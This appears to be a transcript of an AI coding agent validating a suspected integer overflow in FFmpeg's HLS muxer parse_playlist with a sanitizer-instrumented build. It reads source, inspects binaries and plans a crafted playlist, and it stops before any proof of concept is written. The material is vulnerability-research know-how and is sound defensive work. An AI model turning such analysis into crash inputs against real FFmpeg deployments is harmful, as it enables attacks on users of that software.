@@ -1,0 +1,2423 @@
+OpenAI Codex v0.136.0
+--------
+workdir: /home/kery-qi/yf/ffmpeg
+model: gpt-5.5
+provider: popcornapi
+approval: never
+sandbox: danger-full-access
+reasoning effort: high
+reasoning summaries: none
+session id: 019e8d17-6b6a-78d1-b0ce-512d57435703
+--------
+user
+Use $sanitizer-vuln-validator for exactly one CSV-row vulnerability case.
+
+Repository: /home/kery-qi/yf/ffmpeg
+Sanitizer binary: /home/kery-qi/yf/ffmpeg/build
+Output directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003
+CSV source: /home/kery-qi/yf/ffmpeg/FFmpeg.csv
+CSV row number: 3
+CSV row JSON: {"file": "libavformat/hlsenc.c", "function": "parse_playlist", "id": "case-003", "type": "Integer Overflow"}
+Skill helper scripts: /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts
+
+Suggested initialization command:
+
+```bash
+python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py init \
+  --repo /home/kery-qi/yf/ffmpeg \
+  --binary /home/kery-qi/yf/ffmpeg/build \
+  --record /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/row.json \
+  --out /home/kery-qi/yf/ffmpeg/row-validation-output/case-003
+```
+
+Requirements:
+- Use $sanitizer-vuln-validator for exactly one case.
+- Do not process any other CSV rows.
+- Initialize the case workspace from the CSV row JSON.
+- Respect the validation mode constraint: library code may use a harness, but executable-contained code must be confirmed by running the sanitizer-built executable.
+- Write reports/case.md and summary.zh.md.
+- Run: check_completion.py --out OUTPUT --require-zh-report
+- Leave OUTPUT/result.json for the orchestrator.
+- In your final response, state the verdict and the result.json path.
+
+
+codex
+I’ll use the `sanitizer-vuln-validator` workflow for this single row only. I’m going to initialize the case workspace first, then inspect `parse_playlist` and the available FFmpeg sanitizer build to decide the allowed validation mode.
+exec
+/bin/bash -lc "printf '%s
+' '{\"file\":\"libavformat/hlsenc.c\",\"function\":\"parse_playlist\",\"id\":\"case-003\",\"type\":\"Integer Overflow\"}' > /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/row.json && python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py init --repo /home/kery-qi/yf/ffmpeg --binary /home/kery-qi/yf/ffmpeg/build --record /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/row.json --out /home/kery-qi/yf/ffmpeg/row-validation-output/case-003" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+initialized /home/kery-qi/yf/ffmpeg/row-validation-output/case-003
+case: case-003
+
+ERROR: Reconnecting... 1/5
+codex
+The workspace is initialized at `row-validation-output/case-003`. I’m checking the target function, build artifacts, and whether this build path is an executable tree or library build so the evidence mode matches the skill’s constraint.
+exec
+/bin/bash -lc 'rg -n "parse_playlist|hlsenc" libavformat/hlsenc.c' in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+283:static int hlsenc_io_open(AVFormatContext *s, AVIOContext **pb, const char *filename,
+304:static int hlsenc_io_close(AVFormatContext *s, AVIOContext **pb, char *filename)
+588:        ret = hlsenc_io_open(avf, &hls->http_delete, path, &opt);
+594:        hlsenc_io_close(avf, &hls->http_delete, path);
+925:            ret = hlsenc_io_open(s, &vs->out, vs->basename, &options);
+927:            ret = hlsenc_io_open(s, &vs->out, vs->base_output_dirname, &options);
+1193:static int parse_playlist(AVFormatContext *s, const char *url, VariantStream *vs)
+1404:    ret = hlsenc_io_open(s, &hls->m3u8_out, temp_filename, &options);
+1534:    hlsenc_io_close(s, &hls->m3u8_out, temp_filename);
+1588:    ret = hlsenc_io_open(s, byterange_mode ? &hls->m3u8_out : &vs->out, temp_filename, &options);
+1647:        ret = hlsenc_io_open(s, &hls->sub_m3u8_out, temp_vtt_filename, &options);
+1672:    ret = hlsenc_io_close(s, byterange_mode ? &hls->m3u8_out : &vs->out, temp_filename);
+1676:    hlsenc_io_close(s, &hls->sub_m3u8_out, vs->vtt_m3u8_name);
+1837:                if ((err = hlsenc_io_open(s, &vs->out_single_file, vs->basename, &options)) < 0) {
+1843:            if ((err = hlsenc_io_open(s, &vs->out, vs->basename_tmp, &options)) < 0) {
+1853:        if ((err = hlsenc_io_open(s, &vtt_oc->pb, vtt_oc->url, &options)) < 0) {
+2380:    ret = hlsenc_io_open(s, &vs->out, vs->base_output_dirname, &options);
+2385:    hlsenc_io_close(s, &vs->out, hls->fmp4_init_filename);
+2399:    hlsenc_io_close(s, &vs->out, vs->basename_tmp);
+2416:    hlsenc_io_close(s, &vs->out, filename);
+2534:                    hlsenc_io_close(s, &vs->out, vs->base_output_dirname);
+2540:                hlsenc_io_close(s, &vs->vtt_avf->pb, vs->vtt_avf->url);
+2581:                ret = hlsenc_io_open(s, &vs->out, filename, &options);
+2598:                ret = hlsenc_io_close(s, &vs->out, filename);
+2603:                    ret = hlsenc_io_open(s, &vs->out, filename, &options);
+2606:                        ret = hlsenc_io_close(s, &vs->out, filename);
+2791:                    hlsenc_io_close(s, &vs->out, vs->base_output_dirname);
+2797:            ret = hlsenc_io_open(s, &vs->out, filename, &options);
+2810:        ret = hlsenc_io_close(s, &vs->out, filename);
+2814:            ret = hlsenc_io_open(s, &vs->out, filename, &options);
+2820:            ret = hlsenc_io_close(s, &vs->out, filename);
+2828:            hlsenc_io_close(s, &vs->out_single_file, vs->basename);
+3110:            parse_playlist(s, vs->m3u8_name, vs);
+
+exec
+/bin/bash -lc 'git -C /home/kery-qi/yf/ffmpeg status --short && git -C /home/kery-qi/yf/ffmpeg rev-parse HEAD' in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+?? FFmpeg.csv
+?? build/
+?? row-validation-output/
+?? validation-output/
+eaddd1d7140bab19e5a4403d3c0f61fe5f59cb75
+
+exec
+/bin/bash -lc "find /home/kery-qi/yf/ffmpeg/build -maxdepth 2 -type f \\( -perm -111 -o -name '*.a' -o -name '*.so' \\) | head -80" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/ffmpeg/build/libswscale/libswscale.a
+/home/kery-qi/yf/ffmpeg/build/doc/print_options
+/home/kery-qi/yf/ffmpeg/build/libavutil/libavutil.a
+/home/kery-qi/yf/ffmpeg/build/ffprobe
+/home/kery-qi/yf/ffmpeg/build/libavcodec/libavcodec.a
+/home/kery-qi/yf/ffmpeg/build/libswresample/libswresample.a
+/home/kery-qi/yf/ffmpeg/build/libavdevice/libavdevice.a
+/home/kery-qi/yf/ffmpeg/build/ffprobe_g
+/home/kery-qi/yf/ffmpeg/build/ffmpeg_g
+/home/kery-qi/yf/ffmpeg/build/libavformat/libavformat.a
+/home/kery-qi/yf/ffmpeg/build/ffmpeg
+/home/kery-qi/yf/ffmpeg/build/libavfilter/libavfilter.a
+
+exec
+/bin/bash -lc 'ls -la /home/kery-qi/yf/ffmpeg/build && file /home/kery-qi/yf/ffmpeg/build /home/kery-qi/yf/ffmpeg/build/ffmpeg /home/kery-qi/yf/ffmpeg/build/ffprobe 2>/dev/null || true' in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+total 1240292
+drwxrwxr-x 13 kery-qi kery-qi      4096 Jun  3 02:43 .
+drwxrwxr-x 21 kery-qi kery-qi      4096 Jun  3 18:46 ..
+-rw-rw-r--  1 kery-qi kery-qi         0 Jun  3 02:35 .version
+-rw-rw-r--  1 kery-qi kery-qi        41 Jun  3 02:11 Makefile
+-rw-rw-r--  1 kery-qi kery-qi     21978 Jun  3 02:35 config.h
+-rw-rw-r--  1 kery-qi kery-qi     72413 Jun  3 02:35 config_components.h
+drwxrwxr-x  3 kery-qi kery-qi      4096 Jun  3 02:42 doc
+drwxrwxr-x  2 kery-qi kery-qi      4096 Jun  3 02:35 ffbuild
+-rwxrwxr-x  1 kery-qi kery-qi 318991752 Jun  3 02:43 ffmpeg
+-rwxrwxr-x  1 kery-qi kery-qi 318991752 Jun  3 02:43 ffmpeg_g
+-rwxrwxr-x  1 kery-qi kery-qi 315882488 Jun  3 02:43 ffprobe
+-rwxrwxr-x  1 kery-qi kery-qi 315882488 Jun  3 02:43 ffprobe_g
+drwxrwxr-x  2 kery-qi kery-qi      4096 Jun  3 02:42 fftools
+drwxrwxr-x  5 kery-qi kery-qi     69632 Jun  3 02:43 libavcodec
+drwxrwxr-x  2 kery-qi kery-qi      4096 Jun  3 02:42 libavdevice
+drwxrwxr-x  4 kery-qi kery-qi     28672 Jun  3 02:42 libavfilter
+drwxrwxr-x  2 kery-qi kery-qi     36864 Jun  3 02:42 libavformat
+drwxrwxr-x  3 kery-qi kery-qi      4096 Jun  3 02:42 libavutil
+drwxrwxr-x  3 kery-qi kery-qi      4096 Jun  3 02:42 libswresample
+drwxrwxr-x  3 kery-qi kery-qi      4096 Jun  3 02:42 libswscale
+lrwxrwxrwx  1 kery-qi kery-qi        23 Jun  3 02:34 src -> /home/kery-qi/yf/ffmpeg
+drwxrwxr-x  3 kery-qi kery-qi      4096 Jun  3 02:11 tests
+/home/kery-qi/yf/ffmpeg/build:         directory
+/home/kery-qi/yf/ffmpeg/build/ffmpeg:  ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=07081bc6bd21457d2bbcc130ba19ccb3025866a2, for GNU/Linux 3.2.0, with debug_info, not stripped
+/home/kery-qi/yf/ffmpeg/build/ffprobe: ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=83174f283d228e10c0ad4b10825b21abc2a85517, for GNU/Linux 3.2.0, with debug_info, not stripped
+
+codex
+`hlsenc.c` is present both in the static `libavformat.a` and the sanitizer-built `ffmpeg` executable. Since `parse_playlist` is a muxer path reached by `ffmpeg` when appending to an existing HLS playlist, I’m treating the confirming mode as `executable-poc` and will drive the actual `build/ffmpeg` binary rather than relying on a standalone harness.
+exec
+/bin/bash -lc "sed -n '3060,3130p' libavformat/hlsenc.c" in /home/kery-qi/yf/ffmpeg
+exec
+/bin/bash -lc "sed -n '1160,1265p' libavformat/hlsenc.c" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+
+                p = strrchr(vs->m3u8_name, '/');
+                if (p) {
+                    char tmp = *(++p);
+                    *p = '\0';
+                    vs->base_output_dirname = av_asprintf("%s%s", vs->m3u8_name,
+                                                          vs->fmp4_init_filename);
+                    *p = tmp;
+                } else {
+                    vs->base_output_dirname = av_strdup(vs->fmp4_init_filename);
+                }
+                if (!vs->base_output_dirname)
+                    return AVERROR(ENOMEM);
+            }
+        }
+
+        ret = hls->use_localtime ? sls_flag_check_duration_size(hls, vs) : sls_flag_check_duration_size_index(hls);
+        if (ret < 0)
+            return ret;
+
+        if (vs->has_subtitle) {
+            vs->vtt_oformat = av_guess_format("webvtt", NULL, NULL);
+            if (!vs->vtt_oformat)
+                return AVERROR_MUXER_NOT_FOUND;
+
+            p = strrchr(vs->m3u8_name, '.');
+            if (p)
+                *p = '\0';
+
+            vs->vtt_basename = av_asprintf("%s%s", vs->m3u8_name, vtt_pattern);
+            if (!vs->vtt_basename)
+                return AVERROR(ENOMEM);
+
+            if (hls->subtitle_filename) {
+                ret = format_name(hls->subtitle_filename, &vs->vtt_m3u8_name, i, vs->varname);
+                if (ret < 0)
+                    return ret;
+            } else {
+                vs->vtt_m3u8_name = av_asprintf("%s_vtt.m3u8", vs->m3u8_name);
+                if (!vs->vtt_m3u8_name)
+                    return AVERROR(ENOMEM);
+            }
+            if (p)
+                *p = '.';
+        }
+
+        if ((ret = hls_mux_init(s, vs)) < 0)
+            return ret;
+
+        if (hls->flags & HLS_APPEND_LIST) {
+            parse_playlist(s, vs->m3u8_name, vs);
+            vs->discontinuity = 1;
+            if (hls->init_time > 0) {
+                av_log(s, AV_LOG_WARNING, "append_list mode does not support hls_init_time,"
+                       " hls_init_time value will have no effect\n");
+                hls->init_time = 0;
+                hls->recording_time = hls->time;
+            }
+        }
+
+        if ((ret = hls_start(s, vs)) < 0)
+            return ret;
+        vs->number++;
+    }
+
+    return ret;
+}
+
+#define OFFSET(x) offsetof(HLSContext, x)
+#define E AV_OPT_FLAG_ENCODING_PARAM
+static const AVOption options[] = {
+
+ succeeded in 0ms:
+    else
+        vs->last_segment->next = en;
+
+    vs->last_segment = en;
+
+    // EVENT or VOD playlists imply sliding window cannot be used
+    if (hls->pl_type != PLAYLIST_TYPE_NONE)
+        hls->max_nb_segments = 0;
+
+    if (hls->max_nb_segments && vs->nb_entries >= hls->max_nb_segments) {
+        en = vs->segments;
+        if (!en->next->discont_program_date_time && !en->discont_program_date_time)
+            vs->initial_prog_date_time += en->duration;
+        vs->segments = en->next;
+        if (en && hls->flags & HLS_DELETE_SEGMENTS &&
+                !(hls->flags & HLS_SINGLE_FILE)) {
+            en->next = vs->old_segments;
+            vs->old_segments = en;
+            if ((ret = hls_delete_old_segments(s, hls, vs)) < 0)
+                return ret;
+        } else
+            av_freep(&en);
+    } else
+        vs->nb_entries++;
+
+    if (hls->max_seg_size > 0) {
+        return 0;
+    }
+    vs->sequence++;
+
+    return 0;
+}
+
+static int parse_playlist(AVFormatContext *s, const char *url, VariantStream *vs)
+{
+    HLSContext *hls = s->priv_data;
+    AVIOContext *in;
+    int ret = 0, is_segment = 0;
+    int64_t new_start_pos;
+    char line[MAX_URL_SIZE];
+    const char *ptr;
+    const char *end;
+    double discont_program_date_time = 0;
+
+    if ((ret = ffio_open_whitelist(&in, url, AVIO_FLAG_READ,
+                                   &s->interrupt_callback, NULL,
+                                   s->protocol_whitelist, s->protocol_blacklist)) < 0)
+        return ret;
+
+    ff_get_chomp_line(in, line, sizeof(line));
+    if (strcmp(line, "#EXTM3U")) {
+        ret = AVERROR_INVALIDDATA;
+        goto fail;
+    }
+
+    vs->discontinuity = 0;
+    while (!avio_feof(in)) {
+        ff_get_chomp_line(in, line, sizeof(line));
+        if (av_strstart(line, "#EXT-X-MEDIA-SEQUENCE:", &ptr)) {
+            int64_t tmp_sequence = strtoll(ptr, NULL, 10);
+            if (tmp_sequence < vs->sequence)
+              av_log(hls, AV_LOG_VERBOSE,
+                     "Found playlist sequence number was smaller """
+                     "than specified start sequence number: %"PRId64" < %"PRId64", "
+                     "omitting\n", tmp_sequence, hls->start_sequence);
+            else {
+              av_log(hls, AV_LOG_DEBUG, "Found playlist sequence number: %"PRId64"\n", tmp_sequence);
+              vs->sequence = tmp_sequence;
+            }
+        } else if (av_strstart(line, "#EXT-X-DISCONTINUITY", &ptr)) {
+            is_segment = 1;
+            vs->discontinuity = 1;
+        } else if (av_strstart(line, "#EXTINF:", &ptr)) {
+            is_segment = 1;
+            vs->duration = atof(ptr);
+        } else if (av_stristart(line, "#EXT-X-KEY:", &ptr)) {
+            ptr = av_stristr(line, "URI=\"");
+            if (ptr) {
+                ptr += strlen("URI=\"");
+                end = av_stristr(ptr, ",");
+                if (end) {
+                    av_strlcpy(vs->key_uri, ptr, end - ptr);
+                } else {
+                    av_strlcpy(vs->key_uri, ptr, sizeof(vs->key_uri));
+                }
+            }
+
+            ptr = av_stristr(line, "IV=0x");
+            if (ptr) {
+                ptr += strlen("IV=0x");
+                end = av_stristr(ptr, ",");
+                if (end) {
+                    av_strlcpy(vs->iv_string, ptr, end - ptr);
+                } else {
+                    av_strlcpy(vs->iv_string, ptr, sizeof(vs->iv_string));
+                }
+            }
+        } else if (av_strstart(line, "#EXT-X-PROGRAM-DATE-TIME:", &ptr)) {
+            struct tm program_date_time;
+            int y,M,d,h,m,s;
+            double ms;
+            if (sscanf(ptr, "%d-%d-%dT%d:%d:%d.%lf", &y, &M, &d, &h, &m, &s, &ms) != 7) {
+                ret = AVERROR_INVALIDDATA;
+                goto fail;
+            }
+
+
+exec
+/bin/bash -lc "build/ffmpeg -hide_banner -version | sed -n '1,40p'" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+ffmpeg version n7.0.3 Copyright (c) 2000-2025 the FFmpeg developers
+built with Ubuntu clang version 18.1.3 (1ubuntu1)
+configuration: --cc=clang --enable-debug --disable-stripping --disable-optimizations --disable-asm --disable-inline-asm --disable-x86asm --extra-cflags='-g -O1 -fno-omit-frame-pointer -fsanitize=address,undefined' --extra-ldflags='-fsanitize=address,undefined'
+libavutil      59.  8.100 / 59.  8.100
+libavcodec     61.  3.100 / 61.  3.100
+libavformat    61.  1.100 / 61.  1.100
+libavdevice    61.  1.100 / 61.  1.100
+libavfilter    10.  1.100 / 10.  1.100
+libswscale      8.  1.100 /  8.  1.100
+libswresample   5.  1.100 /  5.  1.100
+
+exec
+/bin/bash -lc "build/ffmpeg -hide_banner -h muxer=hls | sed -n '1,220p'" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+Muxer hls [Apple HTTP Live Streaming]:
+    Common extensions: m3u8.
+    Default video codec: h264.
+    Default audio codec: aac.
+    Default subtitle codec: webvtt.
+hls muxer AVOptions:
+  -start_number      <int64>      E.......... set first number in the sequence (from 0 to I64_MAX) (default 0)
+  -hls_time          <duration>   E.......... set segment length (default 2)
+  -hls_init_time     <duration>   E.......... set segment length at init list (default 0)
+  -hls_list_size     <int>        E.......... set maximum number of playlist entries (from 0 to INT_MAX) (default 5)
+  -hls_delete_threshold <int>        E.......... set number of unreferenced segments to keep before deleting (from 1 to INT_MAX) (default 1)
+  -hls_vtt_options   <string>     E.......... set hls vtt list of options for the container format used for hls
+  -hls_allow_cache   <int>        E.......... explicitly set whether the client MAY (1) or MUST NOT (0) cache media segments (from INT_MIN to INT_MAX) (default -1)
+  -hls_base_url      <string>     E.......... url to prepend to each playlist entry
+  -hls_segment_filename <string>     E.......... filename template for segment files
+  -hls_segment_options <dictionary> E.......... set segments files format options of hls
+  -hls_segment_size  <int>        E.......... maximum size per segment file, (in bytes) (from 0 to INT_MAX) (default 0)
+  -hls_key_info_file <string>     E.......... file with key URI and key file path
+  -hls_enc           <boolean>    E.......... enable AES128 encryption support (default false)
+  -hls_enc_key       <string>     E.......... hex-coded 16 byte key to encrypt the segments
+  -hls_enc_key_url   <string>     E.......... url to access the key to decrypt the segments
+  -hls_enc_iv        <string>     E.......... hex-coded 16 byte initialization vector
+  -hls_subtitle_path <string>     E.......... set path of hls subtitles
+  -hls_segment_type  <int>        E.......... set hls segment files type (from 0 to 1) (default mpegts)
+     mpegts          0            E.......... make segment file to mpegts files in m3u8
+     fmp4            1            E.......... make segment file to fragment mp4 files in m3u8
+  -hls_fmp4_init_filename <string>     E.......... set fragment mp4 file init filename (default "init.mp4")
+  -hls_fmp4_init_resend <boolean>    E.......... resend fragment mp4 init file after refresh m3u8 every time (default false)
+  -hls_flags         <flags>      E.......... set flags affecting HLS playlist and media file generation (default 0)
+     single_file                  E.......... generate a single media file indexed with byte ranges
+     temp_file                    E.......... write segment and playlist to temporary file and rename when complete
+     delete_segments              E.......... delete segment files that are no longer part of the playlist
+     round_durations              E.......... round durations in m3u8 to whole numbers
+     discont_start                E.......... start the playlist with a discontinuity tag
+     omit_endlist                 E.......... Do not append an endlist when ending stream
+     split_by_time                E.......... split the hls segment by time which user set by hls_time
+     append_list                  E.......... append the new segments into old hls segment list
+     program_date_time              E.......... add EXT-X-PROGRAM-DATE-TIME
+     second_level_segment_index              E.......... include segment index in segment filenames when use_localtime
+     second_level_segment_duration              E.......... include segment duration in segment filenames when use_localtime
+     second_level_segment_size              E.......... include segment size in segment filenames when use_localtime
+     periodic_rekey               E.......... reload keyinfo file periodically for re-keying
+     independent_segments              E.......... add EXT-X-INDEPENDENT-SEGMENTS, whenever applicable
+     iframes_only                 E.......... add EXT-X-I-FRAMES-ONLY, whenever applicable
+  -strftime          <boolean>    E.......... set filename expansion with strftime at segment creation (default false)
+  -strftime_mkdir    <boolean>    E.......... create last directory component in strftime-generated filename (default false)
+  -hls_playlist_type <int>        E.......... set the HLS playlist type (from 0 to 2) (default 0)
+     event           1            E.......... EVENT playlist
+     vod             2            E.......... VOD playlist
+  -method            <string>     E.......... set the HTTP method(default: PUT)
+  -hls_start_number_source <int>        E.......... set source of first number in sequence (from 0 to 3) (default generic)
+     generic         0            E.......... start_number value (default)
+     epoch           1            E.......... seconds since epoch
+     epoch_us        3            E.......... microseconds since epoch
+     datetime        2            E.......... current datetime as YYYYMMDDhhmmss
+  -http_user_agent   <string>     E.......... override User-Agent field in HTTP header
+  -var_stream_map    <string>     E.......... Variant stream map string
+  -cc_stream_map     <string>     E.......... Closed captions stream map string
+  -master_pl_name    <string>     E.......... Create HLS master playlist with this name
+  -master_pl_publish_rate <int>        E.......... Publish master play list every after this many segment intervals (from 0 to UINT32_MAX) (default 0)
+  -http_persistent   <boolean>    E.......... Use persistent HTTP connections (default false)
+  -timeout           <duration>   E.......... set timeout for socket I/O operations (default -0.000001)
+  -ignore_io_errors  <boolean>    E.......... Ignore IO errors for stable long-duration runs with network output (default false)
+  -headers           <string>     E.......... set custom HTTP headers, can override built in default headers
+
+
+codex
+The build is ASan+UBSan, so signed integer overflow is capturable if the suspected arithmetic reaches an instrumented operation. I’m narrowing the candidate arithmetic inside `parse_playlist`, especially timestamp parsing and sequence handling, then I’ll craft a playlist that `-hls_flags append_list` forces FFmpeg to parse.
+exec
+/bin/bash -lc "sed -n '1230,1355p' libavformat/hlsenc.c" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+            is_segment = 1;
+            vs->discontinuity = 1;
+        } else if (av_strstart(line, "#EXTINF:", &ptr)) {
+            is_segment = 1;
+            vs->duration = atof(ptr);
+        } else if (av_stristart(line, "#EXT-X-KEY:", &ptr)) {
+            ptr = av_stristr(line, "URI=\"");
+            if (ptr) {
+                ptr += strlen("URI=\"");
+                end = av_stristr(ptr, ",");
+                if (end) {
+                    av_strlcpy(vs->key_uri, ptr, end - ptr);
+                } else {
+                    av_strlcpy(vs->key_uri, ptr, sizeof(vs->key_uri));
+                }
+            }
+
+            ptr = av_stristr(line, "IV=0x");
+            if (ptr) {
+                ptr += strlen("IV=0x");
+                end = av_stristr(ptr, ",");
+                if (end) {
+                    av_strlcpy(vs->iv_string, ptr, end - ptr);
+                } else {
+                    av_strlcpy(vs->iv_string, ptr, sizeof(vs->iv_string));
+                }
+            }
+        } else if (av_strstart(line, "#EXT-X-PROGRAM-DATE-TIME:", &ptr)) {
+            struct tm program_date_time;
+            int y,M,d,h,m,s;
+            double ms;
+            if (sscanf(ptr, "%d-%d-%dT%d:%d:%d.%lf", &y, &M, &d, &h, &m, &s, &ms) != 7) {
+                ret = AVERROR_INVALIDDATA;
+                goto fail;
+            }
+
+            program_date_time.tm_year = y - 1900;
+            program_date_time.tm_mon = M - 1;
+            program_date_time.tm_mday = d;
+            program_date_time.tm_hour = h;
+            program_date_time.tm_min = m;
+            program_date_time.tm_sec = s;
+            program_date_time.tm_isdst = -1;
+
+            discont_program_date_time = mktime(&program_date_time);
+            discont_program_date_time += (double)(ms / 1000);
+        } else if (av_strstart(line, "#", NULL)) {
+            continue;
+        } else if (line[0]) {
+            if (is_segment) {
+                char *new_file = av_strdup(line);
+                if (!new_file) {
+                    ret = AVERROR(ENOMEM);
+                    goto fail;
+                }
+                ff_format_set_url(vs->avf, new_file);
+                is_segment = 0;
+                new_start_pos = avio_tell(vs->avf->pb);
+                vs->size = new_start_pos - vs->start_pos;
+                ret = hls_append_segment(s, hls, vs, vs->duration, vs->start_pos, vs->size);
+                if (discont_program_date_time) {
+                    vs->last_segment->discont_program_date_time = discont_program_date_time;
+                    discont_program_date_time += vs->duration;
+                }
+                if (ret < 0)
+                    goto fail;
+                vs->start_pos = new_start_pos;
+            }
+        }
+    }
+
+fail:
+    avio_close(in);
+    return ret;
+}
+
+static void hls_free_segments(HLSSegment *p)
+{
+    HLSSegment *en;
+
+    while (p) {
+        en = p;
+        p = p->next;
+        av_freep(&en);
+    }
+}
+
+static int hls_rename_temp_file(AVFormatContext *s, AVFormatContext *oc)
+{
+    size_t len = strlen(oc->url);
+    char *final_filename = av_strdup(oc->url);
+    int ret;
+
+    if (!final_filename)
+        return AVERROR(ENOMEM);
+    final_filename[len-4] = '\0';
+    ret = ff_rename(oc->url, final_filename, s);
+    oc->url[len-4] = '\0';
+    av_freep(&final_filename);
+    return ret;
+}
+
+static const char* get_relative_url(const char *master_url, const char *media_url)
+{
+    const char *p = strrchr(master_url, '/');
+    size_t base_len = 0;
+
+    if (!p) p = strrchr(master_url, '\\');
+
+    if (p) {
+        base_len = p - master_url;
+        if (av_strncasecmp(master_url, media_url, base_len)) {
+            av_log(NULL, AV_LOG_WARNING, "Unable to find relative url\n");
+            return NULL;
+        }
+    } else {
+        return media_url;
+    }
+
+    return media_url + base_len + 1;
+}
+
+static int64_t get_stream_bit_rate(AVStream *stream)
+{
+    const AVPacketSideData *sd = av_packet_side_data_get(
+        stream->codecpar->coded_side_data, stream->codecpar->nb_coded_side_data,
+
+exec
+/bin/bash -lc 'rg -n "parse_playlist|EXT-X-PROGRAM-DATE-TIME|DISCONTINUITY|MEDIA-SEQUENCE" -S tests libavformat | head -100' in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+libavformat/hls.c:614:/* used by parse_playlist to allocate a new variant+playlist when the
+libavformat/hls.c:779:static int parse_playlist(HLSContext *c, const char *url,
+libavformat/hls.c:891:        } else if (av_strstart(line, "#EXT-X-MEDIA-SEQUENCE:", &ptr)) {
+libavformat/hls.c:898:                av_log(c->ctx, AV_LOG_DEBUG, "MEDIA-SEQUENCE higher than "
+libavformat/hls.c:1566:            if ((ret = parse_playlist(c, v->url, v, NULL)) < 0) {
+libavformat/hls.c:1792:        parse_playlist(c, pls->url, pls, NULL);
+libavformat/hls.c:2004:    if ((ret = parse_playlist(c, s->url, NULL, s->pb)) < 0)
+libavformat/hls.c:2017:            if ((ret = parse_playlist(c, pls->url, pls, NULL)) < 0) {
+libavformat/hls.c:2018:                av_log(s, AV_LOG_WARNING, "parse_playlist error %s [%s]\n", av_err2str(ret), pls->url);
+libavformat/hls.c:2596:        strstr(p->buf, "#EXT-X-MEDIA-SEQUENCE:")) {
+libavformat/hlsenc.c:1193:static int parse_playlist(AVFormatContext *s, const char *url, VariantStream *vs)
+libavformat/hlsenc.c:1218:        if (av_strstart(line, "#EXT-X-MEDIA-SEQUENCE:", &ptr)) {
+libavformat/hlsenc.c:1229:        } else if (av_strstart(line, "#EXT-X-DISCONTINUITY", &ptr)) {
+libavformat/hlsenc.c:1257:        } else if (av_strstart(line, "#EXT-X-PROGRAM-DATE-TIME:", &ptr)) {
+libavformat/hlsenc.c:1606:        avio_printf(byterange_mode ? hls->m3u8_out : vs->out, "#EXT-X-DISCONTINUITY\n");
+libavformat/hlsenc.c:3110:            parse_playlist(s, vs->m3u8_name, vs);
+libavformat/hlsenc.c:3162:    {"program_date_time", "add EXT-X-PROGRAM-DATE-TIME", 0, AV_OPT_TYPE_CONST, {.i64 = HLS_PROGRAM_DATE_TIME }, 0, UINT_MAX,   E, .unit = "flags"},
+libavformat/hlsplaylist.c:113:    avio_printf(out, "#EXT-X-MEDIA-SEQUENCE:%"PRId64"\n", sequence);
+libavformat/hlsplaylist.c:114:    av_log(NULL, AV_LOG_VERBOSE, "EXT-X-MEDIA-SEQUENCE:%"PRId64"\n", sequence);
+libavformat/hlsplaylist.c:149:        avio_printf(out, "#EXT-X-DISCONTINUITY\n");
+libavformat/hlsplaylist.c:183:        avio_printf(out, "#EXT-X-PROGRAM-DATE-TIME:%s.%03d%s\n", buf0, milli, buf1);
+libavformat/segment.c:294:        avio_printf(seg->list_pb, "#EXT-X-MEDIA-SEQUENCE:%d\n", seg->segment_list_entries->index);
+libavformat/segment.c:298:        av_log(s, AV_LOG_VERBOSE, "EXT-X-MEDIA-SEQUENCE:%d\n",
+libavformat/hlsproto.c:101:static int parse_playlist(URLContext *h, const char *url)
+libavformat/hlsproto.c:133:        } else if (av_strstart(line, "#EXT-X-MEDIA-SEQUENCE:", &ptr)) {
+libavformat/hlsproto.c:214:    if ((ret = parse_playlist(h, s->playlisturl)) < 0)
+libavformat/hlsproto.c:227:        if ((ret = parse_playlist(h, s->playlisturl)) < 0)
+libavformat/hlsproto.c:271:            if ((ret = parse_playlist(h, s->playlisturl)) < 0)
+
+exec
+/bin/bash -lc "sed -n '1,220p' /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/reports/case.md 2>/dev/null || true && ls -R /home/kery-qi/yf/ffmpeg/row-validation-output/case-003 | sed -n '1,160p'" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+# case-003 - sanitizer validation report
+
+## Verdict
+
+- Status: pending
+- Sanitizer evidence: pending
+- Reason: pending
+
+## Target
+
+- Repository: /home/kery-qi/yf/ffmpeg
+- Commit: eaddd1d7140bab19e5a4403d3c0f61fe5f59cb75
+- Worktree dirty at init: True
+- Binary: /home/kery-qi/yf/ffmpeg/build
+- Binary SHA-256: None
+- Sanitizer family: 
+
+## Validation Mode
+
+- Mode: pending
+- Mode reason: pending
+- Confirming target: pending
+- Auxiliary harness used: pending
+
+## Harness Details
+
+- Harness used: pending
+- Harness necessity: pending
+- Related library: pending
+- Related library API/entrypoint: pending
+- Harness design rationale: pending
+- Harness evidence role: pending
+
+## Workspace
+
+- Output directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003
+- Workspace directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/workspace
+- Build directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/build
+- PoC directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs
+- Input directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs
+- Run directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs
